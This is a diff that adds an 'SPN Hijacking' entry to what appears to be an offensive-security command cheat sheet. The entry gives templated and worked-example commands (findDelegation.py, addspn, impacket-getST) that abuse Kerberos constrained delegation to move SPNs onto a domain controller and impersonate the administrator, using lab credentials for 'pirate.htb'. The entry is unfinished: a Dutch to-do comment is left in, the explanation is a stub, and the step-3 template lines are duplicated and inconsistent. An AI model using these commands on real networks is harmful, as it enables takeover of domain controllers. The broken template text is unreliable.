@@ -759,6 +759,75 @@ swaks --to RECIEVER@example.com --from SENDER@example.com -ap --attach @config.L
 
 ##### END EXPLOITATION`
             },
+            {
+                "title": "SPN Hijacking",
+                "explanation": "Hijack ",
+                "language": bash,
+                "command": "SPN hijacking",
+                "command_variation": `##### REQUIREMENTS:
+# 1. Write access to SPNs on both the source and target computer/user accounts
+# 2. Constrained delegation (with or without protocol transition) configured for the SPNs you control
+# 3. The ability to impersonate a privileged user (not in Protected Users / not marked as sensitive)
+
+##### REFERENCE:
+# https://www.thehacker.recipes/ad/movement/kerberos/delegations/constrained
+
+##### START exploitation
+
+# Summary of the attack
+# Move SPNs from a low-value target (e.g., WEB01$) to a high-value target (e.g., DC01$).
+# Since constrained delegation allows impersonation to those SPNs, you can now obtain
+# a service ticket for the DC by impersonating a privileged user.
+
+# 1. show SPNs listed in the KCD configuration
+findDelegation.py "{{DOMAIN}}.{{ROOTDNS}}"/"{{USERNAME}}":'{{PASSWORD}}'
+
+# 2. view the SPN's of web01$ and dc01$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'web01\$' -q '{{RHOST}}'
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'dc01\$' -q '{{RHOST}}'
+
+# 3. remove the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' from web01$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'web01\$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'web01\$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+
+### hier verder + aanpassen van commentaar boven commando's
+
+# 4. add the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' to dc01$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'dc01\$' -s 'HTTP/WEB01.pirate.htb' dc01.pirate.htb
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'dc01\$' -s 'HTTP/WEB01' dc01.pirate.htb
+
+# 5. request a service ticket, as the administrator user, since the user a.white_adm has delegationrights to the 'HTTP/WEB01.pirate.htb' and 'HTTP/WEB01' SPN
+impacket-getST -spn 'HTTP/WEB01.{{DOMAIN}}.htb' -impersonate "administrator" '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}' -altservice 'CIFS/DC01.{{DOMAIN}}.htb' -dc-ip 10.129.17.89
+
+### --- EXAMPLE SCENARIO --- ###
+# 1. show SPNs listed in the KCD configuration
+findDelegation.py "pirate.htb"/"a.white_adm":'Password@123'
+
+# OUTPUT: 
+# AccountName\tAccountType\tDelegationType\t\t\t\t\tDelegationRightsTo\t\tSPN 
+# -----------\t\t-----------\t\t\t----------------------------------\t\t\t\t---------------------\t\t\t----------
+# DC01$\t\tComputer\t\tUnconstrained\t\t\t\t\tN/A\t\t\t\t\tYes        
+# a.white_adm\tPerson\t\t\tConstrained w/ Protocol Transition\thttp/WEB01.pirate.htb\tYes        
+# a.white_adm\tPerson\t\t\tConstrained w/ Protocol Transition\tHTTP/WEB01\t\t\tYes
+
+# 2. view the SPN's of web01$ and dc01$
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'web01\$' -q '10.129.17.89'
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'dc01\$' -q '10.129.17.89'
+
+# 3. remove the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' from web01$
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'web01$' -s 'HTTP/WEB01.pirate.htb' -r dc01.pirate.htb
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'web01$' -s 'HTTP/WEB01' -r dc01.pirate.htb
+
+# 4. add the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' to dc01$
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'dc01$' -s 'HTTP/WEB01.pirate.htb' dc01.pirate.htb
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'dc01$' -s 'HTTP/WEB01' dc01.pirate.htb
+
+# 5. request a service ticket, as the administrator user, since the user a.white_adm has delegationrights to the 'HTTP/WEB01.pirate.htb' and 'HTTP/WEB01' SPN
+impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate'/'a.white_adm':'Password@123' -altservice 'CIFS/DC01.pirate.htb' -dc-ip 10.129.17.89
+### --- EXAMPLE SCENARIO --- ###
+
+##### END EXPLOITATION`
+            },
         ]
     }
 ]
